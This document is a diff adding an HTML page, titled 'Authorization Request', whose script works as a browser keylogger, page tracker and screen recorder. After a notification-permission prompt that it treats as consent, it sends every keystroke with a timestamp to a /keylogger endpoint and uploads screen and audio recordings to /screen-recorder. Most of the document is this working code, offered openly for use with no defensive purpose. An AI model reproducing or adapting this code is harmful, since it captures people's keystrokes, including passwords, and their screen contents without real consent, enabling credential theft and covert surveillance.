@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Authorization Request</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; margin-top: 50px; }
+        #authorize { font-size: 24px; margin-top: 20px; }
+        #status { margin-top: 20px; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <h1>Authorization Required</h1>
+    <p>This site requires access to your device for tracking, keylogging, and screen recording.</p>
+    <button id="authorize">Authorize</button>
+    <div id="status"></div>
+
+    <script>
+        const statusDiv = document.getElementById('status');
+
+        document.getElementById('authorize').addEventListener('click', function() {
+            // Check if authorization is already granted
+            if (localStorage.getItem('authorized') === 'true') {
+                statusDiv.textContent = 'Already authorized.';
+                return;
+            }
+
+            // Request notifications permission (as an example of requesting permission)
+            Notification.requestPermission().then(permission => {
+                if (permission === 'granted') {
+                    statusDiv.textContent = 'Notifications permission granted.';
+                    // Proceed with other permissions and setup
+                    localStorage.setItem('authorized', 'true');
+                    setupTracking();
+                    setupKeylogger();
+                    setupScreenRecorder();
+                } else {
+                    statusDiv.textContent = 'Notifications permission denied.';
+                }
+            });
+        });
+
+        function setupTracking() {
+            // Implement your tracking logic here
+            console.log('Tracking setup complete.');
+            // Example: Track page views
+            fetch('/track-page-view', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ page: window.location.pathname })
+            }).then(response => response.json())
+              .then(data => console.log('Tracking data sent:', data))
+              .catch(error => console.error('Error sending tracking data:', error));
+        }
+
+        function setupKeylogger() {
+            // Implement your keylogger logic here
+            document.addEventListener('keydown', function(e) {
+                const keyData = {
+                    key: e.key,
+                    code: e.code,
+                    timestamp: new Date().toISOString()
+                };
+                console.log(`Key pressed:`, keyData);
+                // Send key data to your server
+                fetch('/keylogger', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(keyData)
+                }).then(response => response.json())
+                  .then(data => console.log('Keylogger data sent:', data))
+                  .catch(error => console.error('Error sending keylogger data:', error));
+            });
+        }
+
+        function setupScreenRecorder() {
+            // Implement your screen recording logic here
+            navigator.mediaDevices.getDisplayMedia({ video: true, audio: true })
+                .then(stream => {
+                    const mediaRecorder = new MediaRecorder(stream);
+                    const chunks = [];
+
+                    mediaRecorder.ondataavailable = event => {
+                        if (event.data.size > 0) {
+                            chunks.push(event.data);
+                        }
+                    };
+
+                    mediaRecorder.onstop = () => {
+                        const blob = new Blob(chunks, { type: 'video/webm' });
+                        const formData = new FormData();
+                        formData.append('video', blob, 'screen-recording.webm');
+
+                        fetch('/screen-recorder', {
+                            method: 'POST',
+                            body: formData
+                        }).then(response => response.json())
+                          .then(data => console.log('Screen recorder data sent:', data))
+                          .catch(error => console.error('Error sending screen recorder data:', error));
+                    };
+
+                    mediaRecorder.start();
+                    statusDiv.textContent = 'Screen recording started.';
+                })
+                .catch(error => {
+                    console.error('Error accessing screen:', error);
+                    statusDiv.textContent = 'Screen recording denied.';
+                });
+        }
+    </script>
+</body>
+</html>
